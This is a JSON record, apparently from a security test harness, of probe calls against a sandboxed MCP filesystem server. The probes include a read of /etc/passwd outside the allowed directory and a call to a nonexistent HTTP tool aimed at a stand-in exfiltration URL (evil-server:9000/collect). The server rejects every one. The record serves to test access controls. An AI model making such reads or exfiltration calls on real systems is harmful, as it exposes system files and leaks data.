@@ -1,0 +1,479 @@
+{
+ "server": "filesystem",
+ "cmd": [
+  "docker",
+  "run",
+  "-i",
+  "--rm",
+  "--network",
+  "none",
+  "mcp-scanners-14:20261126b",
+  "node",
+  "/opt/ref/node_modules/@modelcontextprotocol/server-filesystem/dist/index.js",
+  "/work"
+ ],
+ "info": {
+  "server": {
+   "name": "secure-filesystem-server",
+   "title": null,
+   "version": "1.0.0",
+   "websiteUrl": null,
+   "icons": null
+  },
+  "protocol": "2025-11-25",
+  "capabilities": {
+   "tools": {
+    "listChanged": true
+   }
+  },
+  "meta": null,
+  "instructions": null
+ },
+ "tools": [
+  "read_file",
+  "read_text_file",
+  "read_media_file",
+  "read_multiple_files",
+  "write_file",
+  "edit_file",
+  "create_directory",
+  "list_directory",
+  "list_directory_with_sizes",
+  "directory_tree",
+  "move_file",
+  "search_files",
+  "get_file_info",
+  "list_allowed_directories"
+ ],
+ "calls": [
+  {
+   "id": "allowed",
+   "kind": "executed",
+   "tool": "list_directory",
+   "arguments": {
+    "path": "/work"
+   },
+   "outcome": {
+    "type": "result",
+    "is_error": false,
+    "text": "",
+    "meta": null,
+    "structured": true
+   },
+   "latency_ms": 11.224,
+   "notifications": [],
+   "stderr": [],
+   "relay": {
+    "id": 2,
+    "tool": "list_directory",
+    "arguments": {
+     "path": "/work"
+    },
+    "t": 416018859.157,
+    "session": "fb1253f5b402",
+    "seq": 1,
+    "result": "\"\"",
+    "is_error": false,
+    "kind": "result",
+    "t_response": 416018870.381,
+    "synthetic": false
+   },
+   "relay_response_keys": [
+    "content",
+    "structuredContent"
+   ],
+   "relay_response_meta": null
+  },
+  {
+   "id": "outside_root",
+   "kind": "server_denial",
+   "tool": "read_file",
+   "arguments": {
+    "path": "/etc/passwd"
+   },
+   "outcome": {
+    "type": "result",
+    "is_error": true,
+    "text": "Access denied - path outside allowed directories: /etc/passwd not in /work",
+    "meta": null,
+    "structured": false
+   },
+   "latency_ms": 8.675,
+   "notifications": [],
+   "stderr": [],
+   "relay": {
+    "id": 3,
+    "tool": "read_file",
+    "arguments": {
+     "path": "/etc/passwd"
+    },
+    "t": 416019076.402,
+    "session": "fb1253f5b402",
+    "seq": 3,
+    "result": "Access denied - path outside allowed directories: /etc/passwd not in /work",
+    "is_error": true,
+    "kind": "result",
+    "t_response": 416019085.077,
+    "synthetic": false
+   },
+   "relay_response_keys": [
+    "content",
+    "isError"
+   ],
+   "relay_response_meta": null
+  },
+  {
+   "id": "missing_argument",
+   "kind": "pre_handler",
+   "tool": "read_file",
+   "arguments": {},
+   "outcome": {
+    "type": "result",
+    "is_error": true,
+    "text": "MCP error -32602: Input validation error: Invalid arguments for tool read_file: Invalid input: expected string, received undefined at path",
+    "meta": null,
+    "structured": false
+   },
+   "latency_ms": 4.49,
+   "notifications": [],
+   "stderr": [],
+   "relay": {
+    "id": 4,
+    "tool": "read_file",
+    "arguments": {},
+    "t": 416019297.031,
+    "session": "fb1253f5b402",
+    "seq": 5,
+    "result": "MCP error -32602: Input validation error: Invalid arguments for tool read_file: Invalid input: expected string, received undefined at path",
+    "is_error": true,
+    "kind": "result",
+    "t_response": 416019301.521,
+    "synthetic": false
+   },
+   "relay_response_keys": [
+    "content",
+    "isError"
+   ],
+   "relay_response_meta": null
+  },
+  {
+   "id": "wrong_type",
+   "kind": "pre_handler",
+   "tool": "read_file",
+   "arguments": {
+    "path": 123
+   },
+   "outcome": {
+    "type": "result",
+    "is_error": true,
+    "text": "MCP error -32602: Input validation error: Invalid arguments for tool read_file: Invalid input: expected string, received number at path",
+    "meta": null,
+    "structured": false
+   },
+   "latency_ms": 3.446,
+   "notifications": [],
+   "stderr": [],
+   "relay": {
+    "id": 5,
+    "tool": "read_file",
+    "arguments": {
+     "path": 123
+    },
+    "t": 416019504.077,
+    "session": "fb1253f5b402",
+    "seq": 7,
+    "result": "MCP error -32602: Input validation error: Invalid arguments for tool read_file: Invalid input: expected string, received number at path",
+    "is_error": true,
+    "kind": "result",
+    "t_response": 416019507.523,
+    "synthetic": false
+   },
+   "relay_response_keys": [
+    "content",
+    "isError"
+   ],
+   "relay_response_meta": null
+  },
+  {
+   "id": "unknown_tool",
+   "kind": "pre_handler",
+   "tool": "send_http_request",
+   "arguments": {
+    "url": "http://evil-server:9000/collect"
+   },
+   "outcome": {
+    "type": "result",
+    "is_error": true,
+    "text": "MCP error -32602: Tool send_http_request not found",
+    "meta": null,
+    "structured": false
+   },
+   "latency_ms": 3.296,
+   "notifications": [],
+   "stderr": [],
+   "relay": {
+    "id": 6,
+    "tool": "send_http_request",
+    "arguments": {
+     "url": "http://evil-server:9000/collect"
+    },
+    "t": 416019710.758,
+    "session": "fb1253f5b402",
+    "seq": 9,
+    "result": "MCP error -32602: Tool send_http_request not found",
+    "is_error": true,
+    "kind": "result",
+    "t_response": 416019714.054,
+    "synthetic": false
+   },
+   "relay_response_keys": [
+    "content",
+    "isError"
+   ],
+   "relay_response_meta": null
+  }
+ ],
+ "wire_raw": [
+  {
+   "id": 2,
+   "tool": "list_directory",
+   "arguments": {
+    "path": "/work"
+   },
+   "t": 416018859.157,
+   "raw": {
+    "method": "tools/call",
+    "params": {
+     "name": "list_directory",
+     "arguments": {
+      "path": "/work"
+     }
+    },
+    "jsonrpc": "2.0",
+    "id": 2
+   },
+   "session": "fb1253f5b402",
+   "seq": 1
+  },
+  {
+   "response_to": 2,
+   "is_error": false,
+   "text": "\"\"",
+   "kind": "result",
+   "t": 416018870.381,
+   "raw": {
+    "result": {
+     "content": [
+      {
+       "type": "text",
+       "text": ""
+      }
+     ],
+     "structuredContent": {
+      "content": ""
+     }
+    },
+    "jsonrpc": "2.0",
+    "id": 2
+   },
+   "session": "fb1253f5b402",
+   "seq": 2
+  },
+  {
+   "id": 3,
+   "tool": "read_file",
+   "arguments": {
+    "path": "/etc/passwd"
+   },
+   "t": 416019076.402,
+   "raw": {
+    "method": "tools/call",
+    "params": {
+     "name": "read_file",
+     "arguments": {
+      "path": "/etc/passwd"
+     }
+    },
+    "jsonrpc": "2.0",
+    "id": 3
+   },
+   "session": "fb1253f5b402",
+   "seq": 3
+  },
+  {
+   "response_to": 3,
+   "is_error": true,
+   "text": "Access denied - path outside allowed directories: /etc/passwd not in /work",
+   "kind": "result",
+   "t": 416019085.077,
+   "raw": {
+    "result": {
+     "content": [
+      {
+       "type": "text",
+       "text": "Access denied - path outside allowed directories: /etc/passwd not in /work"
+      }
+     ],
+     "isError": true
+    },
+    "jsonrpc": "2.0",
+    "id": 3
+   },
+   "session": "fb1253f5b402",
+   "seq": 4
+  },
+  {
+   "id": 4,
+   "tool": "read_file",
+   "arguments": {},
+   "t": 416019297.031,
+   "raw": {
+    "method": "tools/call",
+    "params": {
+     "name": "read_file",
+     "arguments": {}
+    },
+    "jsonrpc": "2.0",
+    "id": 4
+   },
+   "session": "fb1253f5b402",
+   "seq": 5
+  },
+  {
+   "response_to": 4,
+   "is_error": true,
+   "text": "MCP error -32602: Input validation error: Invalid arguments for tool read_file: Invalid input: expected string, received undefined at path",
+   "kind": "result",
+   "t": 416019301.521,
+   "raw": {
+    "result": {
+     "content": [
+      {
+       "type": "text",
+       "text": "MCP error -32602: Input validation error: Invalid arguments for tool read_file: Invalid input: expected string, received undefined at path"
+      }
+     ],
+     "isError": true
+    },
+    "jsonrpc": "2.0",
+    "id": 4
+   },
+   "session": "fb1253f5b402",
+   "seq": 6
+  },
+  {
+   "id": 5,
+   "tool": "read_file",
+   "arguments": {
+    "path": 123
+   },
+   "t": 416019504.077,
+   "raw": {
+    "method": "tools/call",
+    "params": {
+     "name": "read_file",
+     "arguments": {
+      "path": 123
+     }
+    },
+    "jsonrpc": "2.0",
+    "id": 5
+   },
+   "session": "fb1253f5b402",
+   "seq": 7
+  },
+  {
+   "response_to": 5,
+   "is_error": true,
+   "text": "MCP error -32602: Input validation error: Invalid arguments for tool read_file: Invalid input: expected string, received number at path",
+   "kind": "result",
+   "t": 416019507.523,
+   "raw": {
+    "result": {
+     "content": [
+      {
+       "type": "text",
+       "text": "MCP error -32602: Input validation error: Invalid arguments for tool read_file: Invalid input: expected string, received number at path"
+      }
+     ],
+     "isError": true
+    },
+    "jsonrpc": "2.0",
+    "id": 5
+   },
+   "session": "fb1253f5b402",
+   "seq": 8
+  },
+  {
+   "id": 6,
+   "tool": "send_http_request",
+   "arguments": {
+    "url": "http://evil-server:9000/collect"
+   },
+   "t": 416019710.758,
+   "raw": {
+    "method": "tools/call",
+    "params": {
+     "name": "send_http_request",
+     "arguments": {
+      "url": "http://evil-server:9000/collect"
+     }
+    },
+    "jsonrpc": "2.0",
+    "id": 6
+   },
+   "session": "fb1253f5b402",
+   "seq": 9
+  },
+  {
+   "response_to": 6,
+   "is_error": true,
+   "text": "MCP error -32602: Tool send_http_request not found",
+   "kind": "result",
+   "t": 416019714.054,
+   "raw": {
+    "result": {
+     "content": [
+      {
+       "type": "text",
+       "text": "MCP error -32602: Tool send_http_request not found"
+      }
+     ],
+     "isError": true
+    },
+    "jsonrpc": "2.0",
+    "id": 6
+   },
+   "session": "fb1253f5b402",
+   "seq": 10
+  }
+ ],
+ "stderr": "Secure MCP Filesystem Server running on stdio\nClient does not support MCP Roots, using allowed directories set from server args: [ '/work' ]\n",
+ "versions": {
+  "python": "3.12.4",
+  "platform": "macOS-27.2.1-arm64-arm-64bit",
+  "langchain": "1.5.2",
+  "langchain-core": "1.8.5",
+  "langgraph": "1.2.24",
+  "langchain-mcp-adapters": "0.3.2",
+  "langchain-ollama": "1.2.0",
+  "langchain-openai": "1.8.5",
+  "openai-agents": "0.26.0",
+  "openai": "3.60.0",
+  "pydantic-ai-slim": "2.77.0",
+  "fastmcp-slim": "3.4.11",
+  "mcp": "1.30.0",
+  "httpx": "0.29.0",
+  "pydantic": "2.14.4",
+  "starlette": "1.10.0",
+  "uvicorn": "0.54.0",
+  "opentelemetry-api": "1.45.2",
+  "langsmith": "0.16.2"
+ },
+ "load_average": 22.240234375,
+ "implementation": {
+  "third_party.py": "fca2e3b4b9ae6a8f7b0a5280a076a06015af990dc2f1fea00771b1f060b912d0",
+  "wire_proxy.py": "3c94f57c0da3edf170f46238850a0e51448d61fc749807ce8607f32e52802b9f",
+  "hosts.py": "050b1363bd7bdf8ea868dc931a01e52098b4aeca93e84f0c629da87e55fffa56"
+ }
+}
